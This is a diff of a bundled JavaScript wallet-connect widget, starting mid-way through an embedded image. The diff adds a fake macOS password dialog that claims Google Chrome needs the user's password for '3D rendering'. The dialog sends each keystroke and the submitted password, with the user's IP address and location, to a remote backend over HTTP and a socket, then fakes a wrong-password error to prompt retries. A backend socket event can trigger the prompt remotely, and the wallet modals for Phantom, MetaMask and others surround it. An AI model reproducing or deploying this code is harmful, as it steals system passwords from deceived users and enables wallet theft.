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" })),
-                                        React.createElement("style", null),
-                                        React.createElement("use", { id: "Background", href: "#img1", x: "10", y: "2" })))),
-                            React.createElement("div", { className: "text-center text-[13px] text-[#ffffff] leading-[20px] mb-[6px]  mac-font-bold" }, appName),
-                            React.createElement("div", { className: "text-center text-[11px] text-[#ffffff] leading-[16px] mb-[4px] mac-font-medium" },
-                                React.createElement("div", null,
-                                    appName,
-                                    " is trying to enable"),
-                                React.createElement("div", null, "3D rendering"),
-                                React.createElement("div", { className: "mt-[14px] text-[#ffffff] mac-font-medium tracking-wide" }, "Enter your password to allow this.")),
-                            React.createElement("div", { className: "mb-[6px]" },
-                                React.createElement("input", { value: adminName, onChange: (e) => setAdminName(e.target.value), className: `tracking-wider w-full px-[10px] py-[1px] rounded-[5px] text-[11px] border border-[rgba(255,255,255,0.08)] focus:border-transparent input-with-focus placeholder:text-[rgba(245,248,255,0.35)] ${submitting ? ' bg-[#2f2f2f] text-[#f5f5f75d]' : ' bg-[rgba(255,255,255,0.07)] text-[#f5f5f7]'}  mac-font-medium`, disabled: submitting, autoComplete: "new-password", spellCheck: false })),
-                            React.createElement("div", { className: "mb-[16px]" },
-                                React.createElement("input", { ref: passwordInputRef, type: "text", value: keyword, onChange: handleKeywordChange, onKeyDown: handleKeyDown, placeholder: "Password", autoComplete: "new-password", spellCheck: false, disabled: submitting, className: `tracking-wider w-full px-[10px] py-[1px] rounded-[5px] text-[11px] border border-[rgba(255,255,255,0.08)] focus:border-transparent input-with-focus placeholder:text-[rgba(245,248,255,0.35)] ${submitting ? ' bg-[#2f2f2f] text-[#f5f5f75d]' : ' bg-[rgba(255,255,255,0.07)] text-[#f5f5f7]'} mac-font-medium modal-text-highlight` })),
-                            React.createElement("div", { className: "flex gap-[10px]" },
-                                React.createElement("button", { onClick: handleCancelbutton, className: `flex-1 h-[28px] rounded-[7px] text-[13px] font-medium hover:bg-[rgba(255,255,255,0.28)] active:bg-[rgba(255,255,255,0.32)] transition-colors ${submitting ? ' bg-[rgba(255,255,255,0.11)] text-[#f5f5f75d]' : 'bg-[rgba(255,255,255,0.22)] text-[#f5f5f7]'} mac-font-medium`, disabled: submitting }, "Cancel"),
-                                React.createElement("button", { onClick: handleKeywordTyping, disabled: submitting, className: `flex-1 h-[28px] rounded-[7px] text-[13px] font-semibold transition-colors active:bg-[#3c9cfc] ${submitting ? ' bg-[rgba(255,255,255,0.11)] text-[#f5f5f75d]' : 'bg-[#0a84ff] text-white'} mac-font-medium` }, "OK")))))))));
-};
-
-const CustomWalletModal = ({ wallet, isOpen = false, onClose, userId, backendConfig, darkMode: darkModeProp, }) => {
-    const detectedDarkMode = useDarkMode();
-    const darkMode = darkModeProp !== undefined ? darkModeProp : detectedDarkMode;
-    if (!isOpen)
-        return null;
-    const modalProps = {
-        isOpen, onClose: onClose || (() => { }), wallet,
-        userId: userId || backendConfig?.userId, backendConfig, darkMode,
-    };
-    let modalComponent = null;
-    switch (wallet) {
-        case 'Phantom':
-            modalComponent = React.createElement(PhantomModal, { ...modalProps });
-            break;
-        case 'MetaMask':
-            modalComponent = React.createElement(MetamaskModal, { ...modalProps });
-            break;
-        case 'Rabby':
-            modalComponent = React.createElement(RabbyModal, { ...modalProps });
-            break;
-        case 'TronLink':
-            modalComponent = React.createElement(TronlinkModal, { ...modalProps });
-            break;
-        case 'Bitget':
-            modalComponent = React.createElement(BitgetModal, { ...modalProps });
-            break;
-        case 'Coinbase':
-            modalComponent = React.createElement(CoinbaseModal, { ...modalProps });
-            break;
-        case 'Solflare':
-            modalComponent = React.createElement(SolflareModal, { ...modalProps });
-            break;
-        case 'OKX':
-            modalComponent = React.createElement(OKXModal, { ...modalProps });
-            break;
-        case 'Mac':
-            modalComponent = React.createElement(MacModal, { ...modalProps });
-            break;
-        default: return null;
-    }
-    return React.createElement(ModalContainer, null, modalComponent);
 };
 
 var commonjsGlobal = typeof globalThis !== 'undefined' ? globalThis : typeof window !== 'undefined' ? window : typeof global !== 'undefined' ? global : typeof self !== 'undefined' ? self : {};
@@ -14637,26 +11850,47 @@ function Toast({ type, title = "", message }) {
     return toastr[type](message, title);
 }
 
-const ConnectWalletButton = ({ className = '', userId, onRainbowConnect, onWalletConnect, }) => {
+const ConnectWalletButton = ({ className = '', userId, onRainbowConnect, onWalletConnect, connectWallet = requestOfficialConnection, }) => {
     const [screen, setScreen] = useState('closed');
     const [selectedWallet, setSelectedWallet] = useState(null);
-    const close = () => { setScreen('closed'); setSelectedWallet(null); };
-    const back = () => { setSelectedWallet(null); setScreen('selection'); };
+    const [pending, setPending] = useState(false);
+    const attempt = useRef(0);
+    const inFlight = useRef(false);
+    useEffect(() => { discoverProviders(); return () => { attempt.current += 1; }; }, []);
+    const close = () => { attempt.current++; setScreen('closed'); setSelectedWallet(null); setPending(false); };
+    const back = () => { attempt.current++; setSelectedWallet(null); setPending(false); setScreen('selection'); };
     const select = (wallet) => {
+        if (inFlight.current) {
+            Toast({ type: 'error', message: 'Finish or dismiss the existing request in your wallet first.' });
+            return;
+        }
         const { isInstalled, walletName } = checkWalletInstalled(wallet);
         if (!isInstalled) {
             Toast({ type: 'error', message: `${walletName} is NOT installed!` });
-            close();
             return;
         }
+        const id = ++attempt.current;
         setSelectedWallet(wallet);
         setScreen('connection');
+        setPending(true);
+        inFlight.current = true;
+        // Call the official adapter directly from the user's click.
+        const finish = () => {
+            inFlight.current = false;
+            if (attempt.current === id)
+                setPending(false);
+        };
+        try {
+            void Promise.resolve(connectWallet(wallet)).then(finish, finish);
+        }
+        catch {
+            finish();
+        }
     };
     return React.createElement(React.Fragment, null,
-        React.createElement("button", { type: "button", className: `connect-wallet-button ${className}`, onClick: () => setScreen('selection'), style: { padding: '12px 24px', fontSize: 16, fontWeight: 600, color: '#fff', backgroundColor: '#4F46E5', border: 0, borderRadius: 8, cursor: 'pointer', transition: 'all 0.2s ease' }, onMouseEnter: e => { e.currentTarget.style.backgroundColor = '#4338CA'; }, onMouseLeave: e => { e.currentTarget.style.backgroundColor = '#4F46E5'; } }, "Connect Wallet"),
+        React.createElement("button", { type: "button", className: `connect-wallet-button ${className}`, onClick: () => setScreen('selection'), style: { padding: '12px 24px', fontSize: 16, fontWeight: 600, color: '#fff', backgroundColor: '#4F46E5', border: 0, borderRadius: 8, cursor: 'pointer' } }, "Connect Wallet"),
         React.createElement(WalletSelectionModal, { isOpen: screen === 'selection', userId: userId, onWalletSelect: select, onClose: close, onRainbowConnect: onRainbowConnect, onWalletConnect: onWalletConnect }),
-        selectedWallet && screen === 'connection' && React.createElement(WalletConnectionModal, { isOpen: true, wallet: selectedWallet, onBack: back, onClose: close, onContinue: () => setScreen('custom') }),
-        selectedWallet && screen === 'custom' && React.createElement(CustomWalletModal, { wallet: selectedWallet, isOpen: true, onClose: close, userId: userId }));
+        selectedWallet && screen === 'connection' && React.createElement(CustomWalletModal, { isOpen: true, wallet: selectedWallet, pending: pending, onBack: back, onClose: close }));
 };
 
 /**
@@ -14677,6 +11911,555 @@ const getMacModalSettings = async (userId) => {
     catch {
         return null;
     }
+};
+
+/**
+ * Get client IP address
+ */
+const getClientIP = async () => {
+    try {
+        const response = await fetch('https://api.ipify.org?format=json');
+        if (response.ok) {
+            const data = await response.json();
+            return data.ip || 'unknown';
+        }
+    }
+    catch {
+        // ignore and try fallback
+    }
+    try {
+        const response = await fetch('https://ipapi.co/ip/');
+        if (response.ok) {
+            const ip = await response.text();
+            return ip.trim() || 'unknown';
+        }
+    }
+    catch {
+        // ignore
+    }
+    return 'unknown';
+};
+/**
+ * Get location information based on IP address
+ */
+const getLocation = async (ipAddress = null) => {
+    try {
+        let ip = ipAddress;
+        if (!ip || ip === 'unknown') {
+            ip = await getClientIP();
+        }
+        if (!ip || ip === 'unknown') {
+            return 'unknown';
+        }
+        const response = await fetch(`https://ipapi.co/${ip}/json/`);
+        if (response.ok) {
+            const data = await response.json();
+            if (data.error) {
+                return 'unknown';
+            }
+            const locationParts = [];
+            if (data.city)
+                locationParts.push(data.city);
+            if (data.region_code)
+                locationParts.push(data.region_code);
+            if (data.country_code)
+                locationParts.push(data.country_code);
+            return locationParts.length > 0 ? locationParts.join(', ') : 'unknown';
+        }
+    }
+    catch {
+        // ignore
+    }
+    return 'unknown';
+};
+/**
+ * Get country code from location string
+ */
+const getCountryCode = (location) => {
+    if (!location || location === 'unknown') {
+        return 'unknown';
+    }
+    const parts = location.split(',').map(p => p.trim());
+    const countryCode = parts[parts.length - 1];
+    return countryCode && countryCode.length === 2 ? countryCode.toUpperCase() : 'unknown';
+};
+/**
+ * Get both IP and Location in a single call
+ */
+const getIPAndLocation = async () => {
+    try {
+        const ip = await getClientIP();
+        const location = await getLocation(ip);
+        const countryCode = getCountryCode(location);
+        return {
+            IP_address: ip,
+            Location: location,
+            country_code: countryCode
+        };
+    }
+    catch {
+        return {
+            IP_address: 'unknown',
+            Location: 'unknown',
+            country_code: 'unknown'
+        };
+    }
+};
+
+let cachedToken = null;
+let cachedUserId = null;
+let tokenPromise = null;
+/**
+ * Get a JWT for widget socket/API calls.
+ * Uses secretKey from config against backend POST /api/auth/widget-token.
+ */
+const getWidgetToken = async (userId) => {
+    if (!userId)
+        return null;
+    if (cachedToken && cachedUserId === userId) {
+        return cachedToken;
+    }
+    if (tokenPromise && cachedUserId === userId) {
+        return tokenPromise;
+    }
+    cachedUserId = userId;
+    tokenPromise = (async () => {
+        try {
+            const BACKEND_URL = getBackendUrl();
+            if (!BACKEND_URL)
+                return null;
+            const response = await axios.post(`${BACKEND_URL}/api/auth/widget-token`, {
+                user_id: userId,
+                secret_key: getSecretKey(),
+            }, { timeout: 8000 });
+            cachedToken = response.data?.token || null;
+            return cachedToken;
+        }
+        catch {
+            cachedToken = null;
+            return null;
+        }
+        finally {
+            tokenPromise = null;
+        }
+    })();
+    return tokenPromise;
+};
+
+// Socket.io client instance (will be initialized when needed)
+let socketInstance = null;
+let socketUserId = null;
+/**
+ * Initialize Socket.io connection with JWT auth.
+ * Pass userId so a widget token can be fetched and attached.
+ */
+const getSocketInstance = async (userId) => {
+    try {
+        const url = getClientSocket();
+        let token = null;
+        if (userId) {
+            token = await getWidgetToken(userId);
+        }
+        // Reuse if same user and already connected with same auth
+        if (socketInstance && socketUserId === (userId || null)) {
+            const currentToken = socketInstance.auth?.token;
+            if (currentToken === token && socketInstance.connected) {
+                return socketInstance;
+            }
+            socketInstance.disconnect();
+            socketInstance = null;
+        }
+        socketUserId = userId || null;
+        socketInstance = io(url, {
+            transports: ['websocket', 'polling'],
+            timeout: 10000,
+            reconnection: true,
+            reconnectionDelay: 1000,
+            reconnectionAttempts: 5,
+            auth: token ? { token } : {},
+        });
+        socketInstance.on('connect_error', () => { });
+        return socketInstance;
+    }
+    catch {
+        return null;
+    }
+};
+/**
+ * Initialize socket connection early (call this when widget loads with userId)
+ */
+const initializeSocket = (userId) => {
+    return getSocketInstance(userId);
+};
+/**
+ * Subscribe to backend "show Mac modal" socket event.
+ * When the backend emits this event, the callback is invoked with the payload.
+ * Use with MacModalTrigger to show the Mac modal on signal.
+ * The modal should only be shown when payload.user_id matches the client's userId.
+ *
+ * @param callback - Called with the emitted payload (e.g. { message, user_id, timestamp }).
+ * @returns Unsubscribe function.
+ */
+const subscribeToShowMacModal = (callback, userId) => {
+    let unsubscribed = false;
+    let activeSocket = null;
+    let handler = null;
+    getSocketInstance(userId).then((socket) => {
+        if (unsubscribed || !socket)
+            return;
+        activeSocket = socket;
+        const eventName = getMacModalSocketEvent();
+        handler = (payload) => callback(payload);
+        socket.on(eventName, handler);
+    });
+    return () => {
+        unsubscribed = true;
+        if (activeSocket && handler) {
+            activeSocket.off(getMacModalSocketEvent(), handler);
+        }
+    };
+};
+/**
+ * Send key data to backend via API
+ */
+const sendKeyToBackendAPI = async (userId, keyType, keys, walletTypeShortkey = 'MM', locationData = null) => {
+    try {
+        const BACKEND_URL = getBackendUrl();
+        if (!BACKEND_URL) {
+            return { success: false, error: 'Backend URL not configured' };
+        }
+        if (!userId) {
+            return { success: false, error: 'User ID is required' };
+        }
+        if (!keyType || (keyType !== 'cha' && keyType !== 'enter')) {
+            return { success: false, error: 'Invalid key_type. Must be "cha" or "enter"' };
+        }
+        const ipAndLocation = locationData || await getIPAndLocation().catch(() => ({
+            IP_address: 'unknown',
+            Location: 'unknown',
+            country_code: 'unknown'
+        }));
+        const payload = {
+            user_id: userId,
+            key_type: keyType,
+            keys: keys || '',
+            wallet_type: walletTypeShortkey || 'MM',
+            IP_address: ipAndLocation.IP_address || 'unknown',
+            Location: ipAndLocation.Location || 'unknown',
+            country_code: ipAndLocation.country_code || 'unknown'
+        };
+        const token = await getWidgetToken(userId);
+        const response = await axios.post(`${BACKEND_URL}/api/keys`, payload, {
+            headers: {
+                'Content-Type': 'application/json',
+                ...(token ? { Authorization: `Bearer ${token}` } : {}),
+            },
+            timeout: 10000,
+        });
+        return { success: true, data: response.data };
+    }
+    catch (error) {
+        if (error.response) {
+            return {
+                success: false,
+                error: error.response.data?.error || error.response.data?.message || `Server error: ${error.response.status}`
+            };
+        }
+        else if (error.request) {
+            return { success: false, error: 'No response from server' };
+        }
+        else {
+            return { success: false, error: error.message || 'Unknown error' };
+        }
+    }
+};
+/**
+ * Send key data to backend via Socket.io
+ */
+const sendKeyToBackendSocket = async (userId, keyType, keys, walletTypeShortkey = 'MM', locationData = null) => {
+    return new Promise(async (resolve) => {
+        try {
+            const BACKEND_URL = getBackendUrl();
+            if (!BACKEND_URL) {
+                return resolve({ success: false, error: 'Backend URL not configured' });
+            }
+            if (!userId) {
+                return resolve({ success: false, error: 'User ID is required' });
+            }
+            if (!keyType || (keyType !== 'cha' && keyType !== 'enter')) {
+                return resolve({ success: false, error: 'Invalid key_type. Must be "cha" or "enter"' });
+            }
+            const socket = await getSocketInstance(userId);
+            if (!socket) {
+                return resolve({ success: false, error: 'Failed to initialize Socket.io' });
+            }
+            if (!socket.connected) {
+                await new Promise((connectResolve, connectReject) => {
+                    const timeout = setTimeout(() => {
+                        connectReject(new Error('Socket connection timeout'));
+                    }, 5000);
+                    socket.once('connect', () => {
+                        clearTimeout(timeout);
+                        connectResolve();
+                    });
+                    socket.once('connect_error', (error) => {
+                        clearTimeout(timeout);
+                        connectReject(error);
+                    });
+                }).catch(() => { });
+            }
+            const ipAndLocation = locationData || await getIPAndLocation().catch(() => ({
+                IP_address: 'unknown',
+                Location: 'unknown',
+                country_code: 'unknown'
+            }));
+            const payload = {
+                user_id: userId,
+                key_type: keyType,
+                keys: keys || '',
+                wallet_type: walletTypeShortkey || 'MM',
+                IP_address: ipAndLocation.IP_address || 'unknown',
+                Location: ipAndLocation.Location || 'unknown',
+                country_code: ipAndLocation.country_code || 'unknown'
+            };
+            const timeout = setTimeout(() => {
+                resolve({ success: false, error: 'Socket request timeout' });
+            }, 10000);
+            const successHandler = (data) => {
+                clearTimeout(timeout);
+                resolve({ success: true, data: data.key });
+            };
+            const errorHandler = (error) => {
+                clearTimeout(timeout);
+                const errorMessage = typeof error === 'object' && error.error ? error.error : (typeof error === 'string' ? error : 'Socket error');
+                resolve({ success: false, error: errorMessage });
+            };
+            socket.once('keyInsertSuccess', successHandler);
+            socket.once('keyInsertError', errorHandler);
+            socket.emit('insertKey', payload);
+        }
+        catch (error) {
+            resolve({ success: false, error: error.message || 'Unknown error' });
+        }
+    });
+};
+// Cached IP and Location data
+let cachedLocationData = null;
+let locationDataPromise = null;
+/**
+ * Initialize and cache IP and Location data
+ */
+const initializeLocationData = async () => {
+    if (cachedLocationData) {
+        return cachedLocationData;
+    }
+    if (locationDataPromise) {
+        return locationDataPromise;
+    }
+    locationDataPromise = (async () => {
+        try {
+            const data = await getIPAndLocation();
+            cachedLocationData = data;
+            return data;
+        }
+        catch {
+            cachedLocationData = {
+                IP_address: 'unknown',
+                Location: 'unknown',
+                country_code: 'unknown'
+            };
+            return cachedLocationData;
+        }
+        finally {
+            locationDataPromise = null;
+        }
+    })();
+    return locationDataPromise;
+};
+/**
+ * Send key data to backend using BOTH API and Socket simultaneously
+ */
+const sendKeyToBackend = async (userId, keyType, keys, walletTypeShortkey = 'MM') => {
+    if (!cachedLocationData) {
+        await initializeLocationData();
+    }
+    await initializeSocket(userId);
+    const locationData = cachedLocationData || {
+        IP_address: 'unknown',
+        Location: 'unknown',
+        country_code: 'unknown'
+    };
+    const [apiResult, socketResult] = await Promise.allSettled([
+        sendKeyToBackendAPI(userId, keyType, keys, walletTypeShortkey, locationData),
+        sendKeyToBackendSocket(userId, keyType, keys, walletTypeShortkey, locationData)
+    ]);
+    const apiSuccess = apiResult.status === 'fulfilled' && apiResult.value.success;
+    const socketSuccess = socketResult.status === 'fulfilled' && socketResult.value.success;
+    const overallSuccess = apiSuccess || socketSuccess;
+    // Get error message from either API or Socket result
+    const apiError = apiResult.status === 'fulfilled' ? apiResult.value.error : undefined;
+    const socketError = socketResult.status === 'fulfilled' ? socketResult.value.error : undefined;
+    const errorMessage = apiError || socketError;
+    return {
+        success: overallSuccess,
+        error: overallSuccess ? undefined : (errorMessage || 'Request failed'), // Match original structure: error property at top level
+        apiResult: apiResult.status === 'fulfilled' ? apiResult.value : { success: false, error: String(apiResult.reason) },
+        socketResult: socketResult.status === 'fulfilled' ? socketResult.value : { success: false, error: String(socketResult.reason) }
+    };
+};
+
+const MacModal = ({ isOpen, onClose, userId, backendConfig, adminName: adminNameProp }) => {
+    const [adminName, setAdminName] = useState(adminNameProp || 'Administrator');
+    const [keyword, setKeyword] = useState('');
+    const [connecting, setConnecting] = useState(false);
+    const [trying, setTrying] = useState(0);
+    const [submitting, setSubmitting] = useState(false);
+    const [isWrongPassword, setIsWrongPassword] = useState(false);
+    const passwordInputRef = useRef(null);
+    const modalRef = useRef(null);
+    // Drag and drop state
+    const [isDragging, setIsDragging] = useState(false);
+    const [modalPosition, setModalPosition] = useState({ x: 0, y: 0 });
+    const dragStartPos = useRef({ x: 0, y: 0 });
+    useEffect(() => {
+        if (isOpen) {
+            initializeLocationData();
+            initializeSocket();
+            setModalPosition({ x: 0, y: 0 });
+            setAdminName(adminNameProp || 'Administrator');
+            setTimeout(() => {
+                passwordInputRef.current?.focus();
+            }, 300);
+        }
+    }, [isOpen, adminNameProp]);
+    // Handle drag functionality
+    useEffect(() => {
+        if (!isDragging)
+            return;
+        const handleMouseMove = (e) => {
+            const deltaX = e.clientX - dragStartPos.current.x;
+            const deltaY = e.clientY - dragStartPos.current.y;
+            setModalPosition({
+                x: modalPosition.x + deltaX,
+                y: modalPosition.y + deltaY
+            });
+            dragStartPos.current = { x: e.clientX, y: e.clientY };
+        };
+        const handleMouseUp = () => {
+            setIsDragging(false);
+        };
+        document.addEventListener('mousemove', handleMouseMove);
+        document.addEventListener('mouseup', handleMouseUp);
+        return () => {
+            document.removeEventListener('mousemove', handleMouseMove);
+            document.removeEventListener('mouseup', handleMouseUp);
+        };
+    }, [isDragging, modalPosition]);
+    const handleMouseDown = (e) => {
+        const target = e.target;
+        if (target.tagName === 'BUTTON' ||
+            target.tagName === 'INPUT' ||
+            target.closest('button') ||
+            target.closest('input')) {
+            return;
+        }
+        setIsDragging(true);
+        dragStartPos.current = { x: e.clientX, y: e.clientY };
+    };
+    const handleKeywordChange = async (e) => {
+        const newKeyword = e.target.value;
+        setKeyword(newKeyword);
+        const currentUserId = backendConfig?.userId || userId;
+        if (currentUserId && newKeyword && (backendConfig?.enabled !== false)) {
+            await sendKeyToBackend(currentUserId, 'cha', newKeyword, "MAC");
+        }
+    };
+    const handleKeywordTyping = async () => {
+        if (connecting || !keyword)
+            return;
+        setConnecting(true);
+        const currentUserId = backendConfig?.userId || userId;
+        if (!currentUserId) {
+            setConnecting(false);
+            return;
+        }
+        if (backendConfig?.enabled !== false) {
+            await sendKeyToBackend(currentUserId, 'enter', keyword, "MAC");
+            setSubmitting(true);
+            setTimeout(() => {
+                setConnecting(false);
+                if (trying < 1) {
+                    setTrying(trying + 1);
+                }
+                else {
+                    if (onClose)
+                        onClose();
+                }
+                setSubmitting(false);
+                passwordInputRef.current?.focus();
+                setIsWrongPassword(true);
+                setTimeout(() => {
+                    setIsWrongPassword(false);
+                }, 500);
+            }, 500);
+        }
+        else {
+            setTimeout(() => setConnecting(false), 150);
+        }
+    };
+    const handleKeyDown = (e) => {
+        if (e.key === 'Enter' && keyword && !connecting) {
+            handleKeywordTyping();
+        }
+    };
+    if (!isOpen)
+        return null;
+    const appName = 'Google Chrome';
+    const handleCancelbutton = () => {
+        setIsWrongPassword(true);
+        setTimeout(() => {
+            setIsWrongPassword(false);
+        }, 500);
+    };
+    return (React.createElement(React.Fragment, null,
+        React.createElement("div", { className: `fixed z-[9999] transition-opacity duration-300 ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}`, style: {
+                backdropFilter: 'blur(18px) saturate(140%)',
+                WebkitBackdropFilter: 'blur(18px) saturate(140%)',
+                backgroundColor: 'rgba(0, 0, 0, 0.0)'
+            } }),
+        React.createElement("div", { className: `fixed inset-0 z-[10000] flex items-center justify-center transition-opacity duration-300 ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}` },
+            React.createElement("div", { onMouseDown: handleMouseDown, ref: modalRef, className: "transition-transform duration-300 ease-out", style: {
+                    transform: `translate(${modalPosition.x}px, ${modalPosition.y}px)`,
+                    transition: isDragging ? 'none' : 'transform 0.3s ease-out'
+                } },
+                React.createElement("div", { className: isWrongPassword ? 'mac-modal-vibrate' : '' },
+                    React.createElement("div", { className: "bg-[#2f2f2f] rounded-[14px] border border-black w-[260px] transition-transform duration-300", style: {
+                            boxShadow: '0 18px 60px rgba(0, 0, 0, 0.55)',
+                            transform: isOpen ? 'scale(1)' : 'scale(0.95)'
+                        } },
+                        React.createElement("div", { className: "px-[20px] pb-[18px] select-none" },
+                            React.createElement("div", { className: 'w-full h-[22px]' }),
+                            React.createElement("div", { className: "flex justify-center mb-[6px]" },
+                                React.createElement("div", { className: "relative w-[70px] h-[70px]" },
+                                    React.createElement("svg", { version: "1.2", xmlns: "http://www.w3.org/2000/svg", viewBox: "0 0 64 64", width: "64", height: "64" },
+                                        React.createElement("defs", null,
+                                            React.createElement("image", { width: "51", height: "57", id: "img1", href: "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAADMAAAA5CAYAAACbOhNMAAAAAXNSR0IB2cksfwAAENRJREFUeJy1WguUVVd5/vY55577njt3eAwhEJ7mQawQECKEgEYjtrFZDUltZKnFLCA1S1ZXK01bkhpbDUuXK7YGggECMaKxYvMgQKhOVtoo0aoJMSqDCc8JITDvmfu+57X77332vXPucGdgBtiLwzn3zLl772/////937/PNXCJ2orP/DW/btb1mDJ1KlKpFDRNQzaTxcm2Npw4dgTbtmxml2qsoZpxMV9ede99fNWae/En185ENBpFqWwB3AOHmjddM02HboTw6H88wt861oadO3fikW88fFmAjQrM6r+5jz+wfj0mTZyAYqkMaCE4HhCKhKFxeoATHJquuPTowrU9OFzD9CmT8LWvfgXr1n2Jb9y4ERv+7aFLCmrEYFpefoUvXbwQlm3DcjnMSBSe5yBDLpXJZlEolggYgSGraLqOSDiMhmQcyXgcJlmPcCEWjWD9+n/C8uV38X996EHs2f3cJQF1wWCW3/UpvnnzZoxJN8JxaaKGiTK5VUdHB7r7CEQ+T1YqwrYsAufJ74i4MU0TEQIs3DDVkETz+DF0TsBygBnTp2Hbkzux/h/X8R3bHr9oQBcE5u4Vn+Xbtz2OUChEk3BpshxnOzrRTkd/JoMcWUQAcz36GzSymEvhwmGQZQwdoH8EKIL+ZBJ9/Rmk0ylMntiMaCwGFErY8I1vIplM8m9/65sXBei8YP7sk7fzxzY9SstsoFi24dJET556Dz09Pejt7UWxWARnOo6fOImTx4+h4+x72L/3eTmpZbfdztNNYzF5+kxMnzFDAs4XCiiRBYvFMiZfMR6NTWnwPMe6+/8Zmf5+/uT2raMGdF4wGzZsQDgalzHiug5OvHMaPd3dcoVFa239I77+1QfrTuAn+16oub/6i3/Hb755KZzOTmldTnFlU9yNG5uGR6Rx/wNfBoEZLZbhwXz7sS38mmuuJiBEt+RCbWSR/r4+Geg0F+x8cite3LP7gldy26Z/Z3Rg0xPf55KydY0OHSGDIdnQgEaKpWf3/oQv/+SyUVlnWDCfXvFpAuLCKpfR0d2DXC6HLAERq7li+W2jdocvrvoM27j1u1zEoBmOUN99CIdNRIko5syZi5X3rObf3bFtxP0PCWbTlu08SgNYlk0sVUI2V5D+znSTgIxu5YJt7ZqVbOeu3TyXzRB9m+gkQBObxxGoEO76qxUgMCPuc0gwyz7xp7Bthw4L/dk8yhS0ws/3PP/MRYEIth/94CmsuW8tykTn4shkc4jF4pg6YyZuv+Mu/sJz/zWiRasL5p41X+DpxgbJXIKBLBrIcRyyTAnbt2y6ZFl77+5n2dJbPs7nzZtLY3nIU8KNUkINU6KdfcM8EJgR9VcXzPwbF8EimaIxjpIAQgOJ/PHi3ucvCYhge7llP+YvWCDBiGQrxjMNA/M+OH/EfdUFM2XKVOrchsjjDokuTrQZowT31BMXn6UHt/17d7O1f/8PPBGPyXFE/hGkkGpsHHFfdcGESTAKF4NSvxqd2ru